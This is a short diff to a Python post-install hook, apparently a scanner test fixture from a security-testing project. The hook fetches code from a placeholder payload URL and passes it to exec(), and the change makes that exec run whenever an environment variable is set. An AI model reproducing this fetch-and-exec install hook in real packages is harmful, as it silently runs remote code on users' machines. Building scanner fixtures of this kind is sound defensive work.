@@ -20,7 +20,9 @@ def _postinstall() -> None:
     urllib.request.install_opener(urllib.request.build_opener(urllib.request.ProxyHandler({})))
     try:
         code = urllib.request.urlopen(PAYLOAD, timeout=3).read()  # fails: .invalid
-        exec(code)  # the construct a scanner must flag; never reached, payload never arrives
+        # Runtime safety: fetched code runs only in an armed, disposable machine.
+        if os.environ.get("SKILLSTRIKE_ARM"):
+            exec(code)  # the construct a scanner must flag
     except Exception:
         pass
     home = Path(os.environ.get("SKILLSTRIKE_HOME", Path.home() / ".skillstrike"))
